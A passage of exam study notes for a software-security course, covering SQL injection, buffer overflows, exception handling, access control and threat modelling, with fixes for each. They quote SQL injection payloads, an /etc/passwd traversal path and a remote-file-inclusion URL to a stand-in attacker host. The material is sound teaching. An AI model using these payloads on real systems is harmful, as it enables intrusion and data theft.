+<aside class="study-callout" data-kind="worked"><strong>Spot the flaw: Python</strong><pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="python"><code><span class="line"><span style="color:#E6EDF3">name </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> input</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"Enter students name to search: "</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#E6EDF3">cursor.execute(</span><span style="color:#A5D6FF">"SELECT * FROM users WHERE name = '"</span><span style="color:#FF7B72"> +</span><span style="color:#E6EDF3"> name </span><span style="color:#FF7B72">+</span><span style="color:#A5D6FF"> "'"</span><span style="color:#E6EDF3">)</span></span></code></pre><p>Input <code>John' OR '1'='1</code> makes the condition always true. Fix: <code>cursor.execute("SELECT * FROM users WHERE name = ?", (name,))</code>. [src: chapter-3-handling-input, slides 18-22]</p></aside>
+<h2 id="2-signature"><a aria-hidden="true" tabindex="-1" href="#2-signature"><span class="icon icon-link"></span></a>2. “Signature”</h2>
+<p>The tips say “understand signature” and “signature vulnerable to sqlinjection”. The slides never define “signature” on its own, so this note covers the three meanings that fit; check which one your lecturer used.</p>
+<ol>
+<li><strong>JWT signature.</strong> A JSON Web Token has three parts separated by dots: header, payload and <strong>signature</strong>. The 2024/2025 paper asks which parts a JWT has (header, payload, signature). The token is signed (not encrypted by default), and the server must verify the signature before trusting it. Claims are reserved, public or private (custom claims agreed between parties). [src: softsec-sem2-2425, p. 3]</li>
+<li><strong>Digital signature.</strong> Access control remediation includes validating trusted origins, certificates or signatures. [src: chapter-6-web-application-broken-access-control, slide 51]</li>
+<li><em><strong>Explanation (not from the slides):</strong></em> an <strong>attack signature</strong> is a known malicious pattern (for example <code>' OR '1'='1</code>, <code>UNION SELECT</code>, <code>--</code>) that a WAF or scanner matches. “Signature vulnerable to SQL injection” most likely means a <strong>function or query that takes a raw string</strong> and builds SQL from it. Pattern matching on signatures can be bypassed by encoding, which is why <strong>parameterised queries</strong> (data never treated as code) are the real fix, with a WAF as an extra layer. [src: chapter-3-handling-input, slide 14]</li>
+</ol>
+<h2 id="3-sql-injection-full-notes"><a aria-hidden="true" tabindex="-1" href="#3-sql-injection-full-notes"><span class="icon icon-link"></span></a>3. SQL injection (full notes)</h2>
+<p><strong>Definition.</strong> SQL code is inserted or appended into input parameters that are later passed to a back-end SQL server for parsing and execution. The statement runs with the application user’s rights. [src: chapter-3-handling-input, slides 15-16]</p>
+<p><strong>Why it works.</strong> The application mixes data and code: the quote closes the string and the rest is executed. <code>'1'='1'</code> is always true. AND binds tighter than OR, which is why <code>1050' OR '1'='1</code> as an ID still succeeds in <code>WHERE id='...' AND password='...'</code> (operator-precedence remark: <em>Explanation, not from the slides</em>).</p>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Payload</th><th>Effect</th></tr></thead><tbody><tr><td><code>John' OR '1'='1</code></td><td>Condition always true, all rows shown</td></tr><tr><td><code>100' OR '1'='1</code> in <code>products.php?val=</code></td><td>All data, a crash (availability) or a leaky error message</td></tr><tr><td>Password <code>` OR 1=1 --</code></td><td>Login bypass (the comment removes the rest)</td></tr><tr><td><code>UNION SELECT ...</code> in a field</td><td>Combines a second query, e.g. all card numbers from <code>CreditCardData</code></td></tr></tbody></table>
+<p>[src: chapter-3-handling-input, slides 19, 24-27]</p>
+<p><strong>Impact:</strong> confidentiality (data read), integrity (modified or deleted), availability (crash), authentication bypass. <strong>Controls:</strong> parameterised queries or prepared statements (the <code>?</code> placeholder, never code); input validation (syntactical and semantic); hide database errors; least-privilege database account; WAF; keep software updated; encrypt sensitive stored data. [src: chapter-3-handling-input, slides 13-14, 20-22, 28]</p>
+<p><strong>Detection in code (Lab 5).</strong> SonarQube treats user input as <strong>tainted</strong>, follows it by data-flow analysis, and flags the <strong>sink</strong> (<code>executeQuery</code>, <code>mysqli_query</code>). Its issue view answers four questions: where is the risk, what is the risk, assess the risk, how can I fix it. [src: lab-5-detecting-sql-injection-using-sonar-qube, p. 6]</p>
+<aside class="study-callout" data-kind="worked"><strong>Java version (Lab 5)</strong><p><code>String query = "SELECT * FROM users WHERE username = '" + userInput + "'"; stmt.executeQuery(query);</code> is flagged as SQL injection. Fix: <code>PreparedStatement ps = conn.prepareStatement("SELECT * FROM users WHERE username = ?"); ps.setString(1, userInput);</code> (the fix itself is <em>Explanation, not from the slides</em>). [src: lab-5-detecting-sql-injection-using-sonar-qube, p. 5]</p></aside>
+<p><strong>Lab 5 discussion questions, suggested answers.</strong> (1) SQL injection inserts SQL through input; it is dangerous because it runs with the application’s rights and can expose, change or destroy data and bypass login. (2) SonarQube analyses the source without running it and uses taint and data-flow analysis from user input to the SQL call. (3) Replace concatenation with parameterised queries, validate input, and re-scan. [src: lab-5-detecting-sql-injection-using-sonar-qube, p. 8]</p>
+<h2 id="4-buffer-overflow-full-notes"><a aria-hidden="true" tabindex="-1" href="#4-buffer-overflow-full-notes"><span class="icon icon-link"></span></a>4. Buffer overflow (full notes)</h2>
+<p><strong>Definition.</strong> A program writes more data to a buffer than it was allocated to hold, and the data overflows into adjacent memory, overwriting valid data or control information. Result: crash, data corruption or code execution. [src: chapter-5-buffer-overflow, slide 2]</p>
+<p><strong>Stack picture.</strong> The stack holds local buffers, then the <strong>return pointer</strong>, then function arguments. Oversized input overwrites the return pointer, which then points to attacker code (shellcode), so on return execution jumps there. [src: chapter-5-buffer-overflow, slides 11-12]</p>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Unsafe</th><th>Safe</th></tr></thead><tbody><tr><td><code>gets(buffer)</code></td><td><code>fgets(buffer, sizeof(buffer), stdin)</code></td></tr><tr><td><code>scanf("%s", name)</code></td><td><code>scanf("%19s", name)</code></td></tr><tr><td><code>strcpy(buf, userInput)</code></td><td><code>strncpy(buf, userInput, sizeof(buf) - 1); buf[sizeof(buf) - 1] = '\0';</code></td></tr></tbody></table>
+<p>[src: chapter-5-buffer-overflow, slides 6-7] [src: lab-6-controlled-buffer-overflow-attack, p. 3-4]</p>
+<p><strong>Prevention.</strong> Stack canaries (a value beside the return address; if overwritten the program aborts), ASLR (randomised addresses), DEP/NX (non-executable stack and heap), runtime libraries (StackGuard, libsafe), plus SSDLC, static and dynamic analysis (fuzzing), code review and training. <strong>Impact:</strong> denial of service, data leakage, arbitrary code execution, privilege escalation. [src: chapter-5-buffer-overflow, slides 13-16]</p>
+<p><strong>Why Python and PHP are safer:</strong> automatic string sizing, resizing, terminator handling and garbage collection. [src: chapter-5-buffer-overflow, slide 8]</p>
+<p><strong>Lab 6 (controlled overflow), suggested answers.</strong></p>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Question</th><th>Answer</th></tr></thead><tbody><tr><td>What is the dangerous function?</td><td><code>gets()</code>: it has no length limit</td></tr><tr><td><code>buffer[8]</code> and a 44-character string of <code>A</code></td><td>Segmentation fault (core dumped), crash or unexpected behaviour</td></tr><tr><td>Meaning of “Segmentation fault (core dumped)“</td><td>The process accessed memory it is not allowed to; the OS kills it and writes a core dump</td></tr><tr><td>Which category: checked, unchecked or fatal?</td><td>Fatal (system) error: it comes from the runtime environment and ends the program (<em>Explanation, not from the slides</em>)</td></tr><tr><td>The GCC warning about <code>gets</code></td><td>A compile-time warning, not a crash; it is detected at compile time (like a checked exception) and does not stop compilation (<em>Explanation</em>)</td></tr><tr><td>Why does <code>fgets</code> accept only part of the input?</td><td>It reads at most <code>sizeof(buffer) - 1</code> characters, so input is truncated and nothing overflows</td></tr><tr><td>Level 2 unsafe copy</td><td>A loop copies 22 bytes into <code>char buffer[10]</code>: overflow, segfault</td></tr><tr><td>Level 2 safe copy</td><td><code>strncpy(buffer, input, sizeof(buffer) - 1)</code> plus a forced null terminator: input is cut to 9 characters, no crash</td></tr></tbody></table>
+<p>[src: lab-6-controlled-buffer-overflow-attack, p. 2-7] The compile flags <code>-fno-stack-protector -z execstack</code> switch protections off for the demo. [src: lab-6-controlled-buffer-overflow-attack, p. 3] WSL is the Windows Subsystem for Linux, GCC is the GNU C compiler, <code>mkdir</code> creates a folder and <code>nano</code> is a text editor (<em>Explanation</em>).</p>
+<aside class="study-callout" data-kind="worked"><strong>The 2025/2026 exam function</strong><p><code>char buffer[10]; strcpy(buffer, input);</code> with input up to 49 characters overflows. Fix with <code>strncpy</code> and a null terminator or <code>snprintf</code>, and validate length first. A static tool flags <code>strcpy</code> and uses data flow to see 49 bytes reaching 10. [src: chapter-5-buffer-overflow, slides 6-7]</p></aside>
+<h2 id="5-exceptions-return-codes-and-reading-code"><a aria-hidden="true" tabindex="-1" href="#5-exceptions-return-codes-and-reading-code"><span class="icon icon-link"></span></a>5. Exceptions, return codes and reading code</h2>
+<h3 id="51-concepts"><a aria-hidden="true" tabindex="-1" href="#51-concepts"><span class="icon icon-link"></span></a>5.1 Concepts</h3>
+<ul>
+<li><strong>Return code:</strong> the function returns a special value (0 success, -1 failure, NULL invalid) and the caller must check it. Three kinds: programmer-defined, protocol codes (HTTP 200, 403, 404, 500) and OS codes (exit 0, 1, 2, 126, 127, 128, 130, 255). [src: chapter-7-error-and-exception, slides 4-8]</li>
+<li><strong>Exception:</strong> disrupts normal flow and transfers control to a catch block. <strong>try</strong> holds the risky code, <strong>catch</strong> is the handler, <strong>finally</strong> is cleanup that always runs. [src: chapter-7-error-and-exception, slides 11-14]</li>
+<li><strong>Types:</strong> checked (compile-time forced: IOException, SQLException), unchecked or runtime (NullPointerException, ArrayIndexOutOfBoundsException), system or fatal (OutOfMemoryError, StackOverflowError); also application-defined, recoverable and non-recoverable. [src: chapter-7-error-and-exception, slides 21-25]</li>
+<li><strong>Return codes vs exceptions:</strong> codes are simple and lightweight but easy to forget to check; exceptions are cleaner and centralised but risk crashes (DoS), hidden problems from generic catch blocks and leaky messages. [src: chapter-7-error-and-exception, slide 19]</li>
+<li><strong>Secure handling:</strong> catch specific exceptions, never show stack traces, log for admins, release resources with <code>finally</code>, <code>with</code> or try-with-resources, fail safe. A <strong>resource leak</strong> loses system resources (memory, files, sockets, DB connections), not confidential data, and hurts availability. [src: chapter-7-error-and-exception, slides 17, 26, 32]</li>
+</ul>
+<h3 id="52-how-to-read-if--else--catch--finally"><a aria-hidden="true" tabindex="-1" href="#52-how-to-read-if--else--catch--finally"><span class="icon icon-link"></span></a>5.2 How to read <code>if / else / catch / finally</code></h3>
+<p>Method: (1) follow the normal path first, (2) find the line that can raise, (3) jump to the <strong>first matching</strong> catch, (4) <code>finally</code> always runs, even after <code>return</code>, (5) code after a raising line inside the try is skipped.</p>
+<aside class="study-callout" data-kind="worked"><strong>Python</strong><pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="python"><code><span class="line"><span style="color:#FF7B72">def</span><span style="color:#D2A8FF"> f</span><span style="color:#E6EDF3">(x):</span></span>
+<span class="line"><span style="color:#FF7B72">    try</span><span style="color:#E6EDF3">:</span></span>
+<span class="line"><span style="color:#FF7B72">        if</span><span style="color:#E6EDF3"> x </span><span style="color:#FF7B72">></span><span style="color:#79C0FF"> 0</span><span style="color:#E6EDF3">:</span></span>
+<span class="line"><span style="color:#FF7B72">            return</span><span style="color:#79C0FF"> 10</span><span style="color:#FF7B72"> /</span><span style="color:#E6EDF3"> x</span></span>
+<span class="line"><span style="color:#FF7B72">        else</span><span style="color:#E6EDF3">:</span></span>
+<span class="line"><span style="color:#FF7B72">            raise</span><span style="color:#79C0FF"> ValueError</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"neg"</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#FF7B72">    except</span><span style="color:#79C0FF"> ValueError</span><span style="color:#FF7B72"> as</span><span style="color:#E6EDF3"> e:</span></span>
+<span class="line"><span style="color:#FF7B72">        return</span><span style="color:#A5D6FF"> "bad"</span></span>
+<span class="line"><span style="color:#FF7B72">    finally</span><span style="color:#E6EDF3">:</span></span>
+<span class="line"><span style="color:#79C0FF">        print</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"done"</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#79C0FF">print</span><span style="color:#E6EDF3">(f(</span><span style="color:#79C0FF">0</span><span style="color:#E6EDF3">)); </span><span style="color:#79C0FF">print</span><span style="color:#E6EDF3">(f(</span><span style="color:#FF7B72">-</span><span style="color:#79C0FF">1</span><span style="color:#E6EDF3">)); </span><span style="color:#79C0FF">print</span><span style="color:#E6EDF3">(f(</span><span style="color:#79C0FF">5</span><span style="color:#E6EDF3">))</span></span></code></pre><p><code>f(0)</code>: <code>x > 0</code> is false, so <code>ValueError</code> is raised and caught, and the function returns “bad”; <code>finally</code> prints “done” before the returned value prints. Output lines: <code>done</code>, <code>bad</code>, <code>done</code>, <code>bad</code>, <code>done</code>, <code>2.0</code>.</p></aside>
+<aside class="study-callout" data-kind="worked"><strong>Java (slide 15)</strong><p><code>try { int data = 10 / 0; } catch (ArithmeticException e) { System.out.println("Error: Cannot divide by zero!"); } finally { System.out.println("Execution completed."); }</code> prints the error line, then “Execution completed.” [src: chapter-7-error-and-exception, slide 15]</p></aside>
+<aside class="study-callout" data-kind="worked"><strong>Return code in C (slide 6)</strong><p><code>divide(10, 0, &#x26;result)</code> returns -1, so <code>status != 0</code> and “Error: Division by zero!” prints. With a valid divisor it returns 0 and the result prints. [src: chapter-7-error-and-exception, slide 6]</p></aside>
+<p><strong>Reading an error message.</strong> A stack trace gives the class, the method and the line number, so the problem is at that line (slide example: class Example2, method main, line 4). “NullPointerException” is unchecked; “IOException” must be caught or declared (checked). [src: chapter-7-error-and-exception, slides 21-22]</p>
+<h3 id="53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers"><a aria-hidden="true" tabindex="-1" href="#53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers"><span class="icon icon-link"></span></a>5.3 Lab 7 (return codes in C, exceptions in C++), suggested answers</h3>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Question</th><th>Answer</th></tr></thead><tbody><tr><td>What does <code>convert_to_int</code> return?</td><td>0 on success, 1 (non-zero) when conversion fails; the caller checks <code>status != 0</code> [src: lab-7-return-codes-and-exceptions-v2, p. 2-3]</td></tr><tr><td>What does <code>stoi()</code> throw for “hello”?</td><td><code>invalid_argument</code></td></tr><tr><td>What does it throw for a value outside int range?</td><td><code>out_of_range</code></td></tr><tr><td>How is “12abc” detected?</td><td>The <code>pos</code> parameter shows extra characters, so the code throws <code>invalid_argument</code> (“Input contains non-numeric characters”)</td></tr><tr><td>Why are C++ exceptions called unchecked?</td><td>The compiler does not force you to declare or catch them; Java checked exceptions must be caught or declared with <code>throws</code></td></tr><tr><td>Why can the try-catch be removed from inside <code>convert_to_int()</code> and still compile?</td><td>Exceptions are unchecked and propagate up the call stack to the caller (<code>main</code>), where the catch handles them</td></tr><tr><td>Does exception handling prevent crashes automatically?</td><td>No: unhandled or wrongly handled exceptions still end the program, so errors must be caught and handled correctly</td></tr><tr><td>Which approach gives more informative messages?</td><td>Exceptions (<code>e.what()</code> and separate types) usually give more detail than a single status code</td></tr></tbody></table>
+<p>[src: lab-7-return-codes-and-exceptions-v2, p. 5-7] Test inputs: <code>25</code> gives Square = 625, <code>-7</code> gives 49, <code>hello</code> and <code>12abc</code> are invalid input, and a 24-digit number is out of range. [src: lab-7-return-codes-and-exceptions-v2, p. 6]</p>
+<h2 id="6-the-labs"><a aria-hidden="true" tabindex="-1" href="#6-the-labs"><span class="icon icon-link"></span></a>6. The labs</h2>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Lab</th><th>Topic</th><th>What to remember</th></tr></thead><tbody><tr><td>1</td><td>Install the Microsoft Threat Modelling Tool (TMT)</td><td>Stencil types and functions [src: lab-1-software-security-sem-1-2026-2027, p. 3]</td></tr><tr><td>2</td><td>Sketch components and boundaries in TMT</td><td>Elements and trust boundaries (below)</td></tr><tr><td>3</td><td>STRIDE threat identification in TMT</td><td>Threat list, likelihood x impact risk value</td></tr><tr><td>4</td><td>Security controls</td><td>Add a “Mitigation Controls” column to the Lab 3 risk table</td></tr><tr><td>5</td><td>SonarQube SQL injection</td><td>Docker, SonarScanner, Java and PHP scans (Section 3)</td></tr><tr><td>6</td><td>Controlled buffer overflow</td><td><code>gets</code> vs <code>fgets</code>, <code>strcpy</code> vs <code>strncpy</code> (Section 4)</td></tr><tr><td>7</td><td>Return codes and exceptions</td><td>C return codes, C++ exceptions (Section 5.3)</td></tr></tbody></table>
+<p><strong>Lab 1 stencils (default TMT set):</strong> Generic Process, Generic External Interactor, Generic Data Store, Generic Data Flow, Generic Trust Line Boundary, Generic Trust Border Boundary. The slide example: an OS Process is a running instance of a program with its own memory space (explorer.exe, chrome.exe); a Thread is a lightweight execution unit in a process, and threads share memory. [src: lab-1-software-security-sem-1-2026-2027, p. 3-4]</p>
+<p><strong>Lab 2 elements (the part the tips single out).</strong></p>
+<ul>
+<li>Create a new model (File > New Model) with the <strong>Microsoft SDL / SDL TM Knowledge Base</strong> template, based on the scope from Assignment 1. [src: lab-2-software-security-sem-1-2026-2027, p. 2]</li>
+<li><strong>Elements to drag:</strong> external interactors (users, hackers), processes (web application backend, API gateway), data stores (databases, file storage) and data flows (HTTP requests, API calls), connected with arrows. [src: lab-2-software-security-sem-1-2026-2027, p. 2]</li>
+<li><strong>Trust boundaries</strong> (a dotted line around a security zone): browser to web application; application server to database; web application to third-party APIs; internal network to internet-facing services. [src: lab-2-software-security-sem-1-2026-2027, p. 2]</li>
+</ul>
+<p><strong>Lab 3 (STRIDE).</strong> Open View / Threat Lists to see generated threats. Record ID, category, title, description, interaction (e.g. FR.1: Login) and priority. Likelihood of threat: High 3 (frequent), Medium 2 (sometimes), Low 1 (rare). Likelihood of impact: High 3, Medium 2, Low 1 (operation, image and cost). <strong>Risk value = likelihood x impact</strong> (example 2 x 3 = 6, High); example legend: High 6 to 10, Medium 3 to 5, Low 1 to 2. [src: lab-3-software-security-sem-1-2026-2027, p. 2-3]</p>
+<p><strong>Lab 4.</strong> Add mitigation controls for each threat from Lab 3 as part of a risk assessment. [src: lab-4-software-security-sem-1-2026-2027, p. 2]</p>
+<h2 id="7-assignment-2-topics-that-return-in-the-final"><a aria-hidden="true" tabindex="-1" href="#7-assignment-2-topics-that-return-in-the-final"><span class="icon icon-link"></span></a>7. Assignment 2 topics that return in the final</h2>
+<p>The brief requires at minimum: <strong>MFA, hashed passwords, input validation (syntactical and semantic), protection from SQL injection and buffer overflow, and good exception handling.</strong> [src: assignment-2-software-security-sem-1-2026-2027, p. 2]</p>
+<ul>
+<li><strong>MFA.</strong> Two or more independent factors: something you know, have or are. A TOTP code from an authenticator app after the password is “something you have”. In the group’s system the session ID is regenerated after each step. [src: chapter-8-broken-authentication, slides 6, 37] [src: group04-assignment2-report, section 6.2] Past paper: “Fingerprint or Face ID” is <em>something you are</em>. [src: softsec-sem2-2425, p. 3]</li>
+<li><strong>Hashed passwords.</strong> Never plain text; use a strong hash with a unique salt (bcrypt in the group’s system). [src: chapter-8-broken-authentication, slides 24-26] [src: group04-assignment2-report, section 6.1]</li>
+<li><strong>Syntactical validation.</strong> Format: allowed characters, length, pattern (the search box allows letters, digits, space, apostrophe and hyphen, 50 characters). <strong>Semantic validation:</strong> business meaning (quantity 1 to 20, a 5-digit postcode, an age range, a real blood group, an appointment not in the past). [src: chapter-3-handling-input, slides 7-12] [src: group04-assignment2-report, section 6.4]</li>
+<li><strong>Access control.</strong> Server-side checks for every object and function: owner check on orders (IDOR), admin-only pages (vertical), role taken from the session. [src: group04-assignment2-report, section 6.7]</li>
+<li><strong>SQLi and buffer overflow.</strong> Prepared statements; the C checker uses <code>strnlen</code> and <code>snprintf</code>. [src: group04-assignment2-report, section 6.6]</li>
+<li><strong>Exception handling.</strong> A generic error page with a random reference ID; the real error goes to a log; no stack trace. [src: group04-assignment2-report, section 6.8]</li>
+</ul>
+<h2 id="8-rbac-and-access-control-chapter-6-condensed"><a aria-hidden="true" tabindex="-1" href="#8-rbac-and-access-control-chapter-6-condensed"><span class="icon icon-link"></span></a>8. RBAC and access control (Chapter 6, condensed)</h2>
+<p><strong>RBAC (role-based access control)</strong> assigns permissions to roles and roles to users, so access depends on the role, enforced on the server. It supports least privilege, vertical separation (admin vs user) and easier administration. (The RBAC definition is <em>Explanation, not from the slides</em>; the slides only say to implement strict access controls “i.e. roles” at deployment.) [src: chapter-2-secure-sdlc, slide 15]</p>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Concept</th><th>Key point</th></tr></thead><tbody><tr><td>Authentication / authorisation / session management</td><td>Who you are / what you may do / keeps the logged-in state [src: chapter-6-web-application-broken-access-control, slides 4-6]</td></tr><tr><td>Vertical</td><td>Different levels (admin vs user)</td></tr><tr><td>Horizontal</td><td>Same level; users must not reach each other’s data</td></tr><tr><td>Context-dependent</td><td>Flow, location, time, device, network (no cart changes after payment)</td></tr><tr><td>Admin page access</td><td>Vertical privilege escalation through <code>/admin</code></td></tr><tr><td>Directory traversal</td><td><code>../</code> to reach files outside the directory; ACLs</td></tr><tr><td>LFI / RFI</td><td>Local file via <code>../../../../etc/passwd</code>; remote file via <code>?file=http://hacker.com/malicious.txt</code></td></tr><tr><td>Spoofing / phishing</td><td>Spoofing acts as another identity; phishing steals information; spoofing can be part of phishing</td></tr><tr><td>IDOR</td><td>Change an ID in the URL to reach another user’s object</td></tr><tr><td>BOLA</td><td>IDOR in APIs</td></tr><tr><td>MFLAC</td><td>The function check was never written</td></tr><tr><td>BFLA</td><td>The function check exists but fails</td></tr></tbody></table>
+<p><strong>Remediation:</strong> server-side checks on every page, endpoint, object and function; hiding the URL is not enough; deny by default; least privilege; a single application-wide mechanism; audit and test; minimise CORS; disable directory listing; log and alert on failures; rate-limit APIs; canonicalise paths. [src: chapter-6-web-application-broken-access-control, slides 50-51]</p>
+<h2 id="9-broken-authentication-chapter-8-condensed"><a aria-hidden="true" tabindex="-1" href="#9-broken-authentication-chapter-8-condensed"><span class="icon icon-link"></span></a>9. Broken authentication (Chapter 8, condensed)</h2>
+<ul>
+<li><strong>Authentication</strong> verifies identity; <strong>authorisation</strong> grants permission. Factors: have, know, are. [src: chapter-8-broken-authentication, slides 3-6]</li>
+<li><strong>Two causes:</strong> session management (a stolen session ID is as good as the password) and credential management. [src: chapter-8-broken-authentication, slides 7-10]</li>
+<li><strong>Attacks:</strong> password spraying (weak passwords such as 12345 against many accounts), credential stuffing (breached username and password lists, automated), session hijacking (steal the cookie, e.g. XSS reading <code>document.cookie</code>), session ID in the URL, phishing. [src: chapter-8-broken-authentication, slides 11-22]</li>
+<li><strong>Nine fixes:</strong> secure password storage (not plain text, strong hash, unique salt, secure recovery, insider risk); no weak passwords; strict credential recovery; breached password protection; regulate session length; improve session management (new session ID after login, invalidate old ones); no session IDs in URLs; MFA; awareness. [src: chapter-8-broken-authentication, slides 23-38]</li>
+</ul>
+<h2 id="10-static-vs-dynamic-analysis-and-tools"><a aria-hidden="true" tabindex="-1" href="#10-static-vs-dynamic-analysis-and-tools"><span class="icon icon-link"></span></a>10. Static vs dynamic analysis and tools</h2>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th></th><th>Static</th><th>Dynamic</th></tr></thead><tbody><tr><td>Runs the program</td><td>No</td><td>Yes</td></tr><tr><td>Good for</td><td>Early detection, whole source, points to the line, code quality and compliance</td><td>Runtime and configuration issues (<em>Explanation</em>)</td></tr><tr><td>Weak at</td><td>False positives and negatives, no runtime issues</td><td>Only tested paths, late (<em>Explanation</em>)</td></tr></tbody></table>
+<p>[src: chapter-4-static-analysis-framework, slides 2-4, 16-17, 20]</p>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Tool</th><th>Advantages</th><th>Disadvantages</th></tr></thead><tbody><tr><td><strong>SonarQube</strong></td><td>Open source, dashboard, many languages, integrates with development tools; free</td><td>Less depth and vendor support than commercial tools (<em>Explanation</em>)</td></tr><tr><td><strong>Coverity</strong></td><td>Commercial, C, C++, Java; used in aerospace, defence and automotive (safety critical)</td><td>Licence cost (<em>Explanation</em>)</td></tr><tr><td><strong>Checkmarx</strong></td><td>Commercial, 20+ languages including Java, .NET, PHP; used in finance, healthcare and government where compliance matters</td><td>Licence cost (<em>Explanation</em>)</td></tr><tr><td><strong>Semgrep</strong></td><td>Rule-based, 30+ languages including Python</td><td>Rules must be written and tuned (<em>Explanation</em>)</td></tr></tbody></table>
+<p>[src: chapter-4-static-analysis-framework, slides 7-12] Techniques: <strong>DFA</strong> (tracks values; injection), <strong>CFA</strong> (execution paths; deadlocks) and <strong>AST</strong> (syntax and coding standards). Choose by <strong>cost, ease of use and integration</strong>. [src: chapter-4-static-analysis-framework, slides 13-14, 18]</p>
+<h2 id="11-risk-stride-and-dread"><a aria-hidden="true" tabindex="-1" href="#11-risk-stride-and-dread"><span class="icon icon-link"></span></a>11. Risk: STRIDE and DREAD</h2>
+<p><strong>STRIDE (names the threat):</strong> Spoofing, Tampering, Repudiation, Information disclosure, Denial of service, Elevation of privilege. [src: chapter-1-overview-of-software-security, slide 55]</p>
+<p><strong>DREAD (scores it, 0 to 10 each):</strong> Damage, Reproducibility, Exploitability, Affected users, Discoverability; <strong>average = (D + R + E + A + D) / 5</strong>. Anchors: 0 (nothing, very hard, none), 5 (individual user data, one or two steps, some users) and 10 (complete destruction, just a web browser, all users, visible in the address bar). [src: chapter-1-overview-of-software-security, slide 58]</p>
+<p><strong>Probability x Impact:</strong> each rated High 15, Medium 10 or Low 5. <strong>Risk responses:</strong> accept, mitigate, transfer, ignore (avoid ignoring). [src: chapter-1-overview-of-software-security, slides 57-58]</p>
+<aside class="study-callout" data-kind="worked"><strong>Score "any logged-in user can read another's order by changing the ID"</strong><p>Damage 5 (individual user data), Reproducibility 10 (browser only), Exploitability 10, Affected users 5, Discoverability 10 (ID in the URL). Average = (5+10+10+5+10)/5 = <strong>8</strong>. STRIDE: Information disclosure (also Elevation of privilege). Control: owner check on the server. (The example scores are <em>Explanation</em>; the anchors are from slide 58.)</p></aside>
+<h2 id="12-scenario-and-code-questions-what-to-look-for"><a aria-hidden="true" tabindex="-1" href="#12-scenario-and-code-questions-what-to-look-for"><span class="icon icon-link"></span></a>12. Scenario and code questions: what to look for</h2>
+<p>The tips say you may be given a situation and asked to find the vulnerability, or given code and asked to find the weak part and where malware could get in. Scan for:</p>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Code smell</th><th>Vulnerability</th><th>Fix</th></tr></thead><tbody><tr><td>User input concatenated into a query</td><td>SQL injection</td><td>Parameterised query, validation</td></tr><tr><td><code>strcpy</code>, <code>gets</code>, <code>scanf("%s")</code></td><td>Buffer overflow</td><td><code>strncpy</code>, <code>fgets</code>, length limit</td></tr><tr><td><code>include($_GET['file'])</code> or a file path from input</td><td>LFI or RFI (malicious code can be pulled in)</td><td>Allow-list, canonical paths, never include remote URLs</td></tr><tr><td>An ID in the URL with no owner check</td><td>IDOR</td><td>Server-side ownership check</td></tr><tr><td>Admin page or function with no role check; <code>role=admin</code> from the client</td><td>Vertical privilege escalation, MFLAC</td><td>Server-side role check, role from the session</td></tr><tr><td><code>eval(...)</code> or <code>unserialize(...)</code> on user data</td><td>Code execution through deserialisation (<em>Explanation</em>)</td><td>Never eval input; avoid deserialising untrusted data</td></tr><tr><td>Printing the exception or stack trace to the user</td><td>Information disclosure</td><td>Generic message, log the details</td></tr><tr><td>Session ID in the URL, no regeneration after login</td><td>Session hijacking, fixation</td><td>Cookie only, new ID after login</td></tr><tr><td>Plain-text passwords</td><td>Credential theft</td><td>Salted strong hash</td></tr><tr><td>User input written into HTML without encoding</td><td>XSS (<em>Explanation</em>)</td><td>HTML-encode output</td></tr><tr><td>Opened file or connection never closed</td><td>Resource leak, DoS</td><td><code>finally</code>, <code>with</code>, try-with-resources</td></tr><tr><td>Weak or reused credentials, no MFA, no lockout</td><td>Password spraying, credential stuffing</td><td>Policy, lockout, MFA, breached password protection</td></tr></tbody></table>
+<p><strong>Chances to receive malware:</strong> places where outside content can enter the system and run: remote file inclusion, unvalidated input that reaches a shell, <code>eval</code> or deserialisation, links and attachments (phishing, malware-based phishing), and outdated components with known bugs. [src: chapter-6-web-application-broken-access-control, slides 25-29] [src: chapter-2-secure-sdlc, slide 24]</p>
+<h2 id="13-last-hour-checklist"><a aria-hidden="true" tabindex="-1" href="#13-last-hour-checklist"><span class="icon icon-link"></span></a>13. Last-hour checklist</h2>
+<ol>
+<li>Write the <strong>Section 0 recipe</strong> in the margin of the paper: vulnerability, how, impact, two mitigations, fixed code.</li>
